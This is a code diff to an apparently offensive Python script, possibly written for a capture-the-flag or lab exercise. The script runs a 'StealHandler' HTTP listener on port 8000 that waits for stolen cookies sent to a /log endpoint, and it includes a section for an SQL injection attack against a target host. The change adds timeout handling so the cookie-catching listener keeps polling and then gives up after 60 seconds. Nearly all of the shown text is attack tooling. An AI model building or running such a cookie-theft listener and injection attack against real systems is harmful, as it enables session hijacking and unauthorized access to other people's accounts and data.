@@ -4,6 +4,8 @@ import re
 import threading
 from http.server import BaseHTTPRequestHandler, HTTPServer
 import sys
+import time
+import socket
 
 target = "http://proxy"
 cookie_received = None
@@ -24,9 +26,18 @@ class StealHandler(BaseHTTPRequestHandler):
 def run_listener():
     print("[*] Listening for stolen cookies on http://0.0.0.0:8000/log?cookie=...")
     server = HTTPServer(("0.0.0.0", 8000), StealHandler)
-    server.timeout = 120
+    server.socket.settimeout(1)  # 1-second timeout per request
+
+    timeout = 60
+    start_time = time.time()
+
     while cookie_received is None:
-        server.handle_request()
+        if time.time() - start_time > timeout:
+            return
+        try:
+            server.handle_request()
+        except socket.timeout:
+            pass  # No request this second, loop again
 
 # === SQL injection attack ===
 def sqli_attack(auto=False):
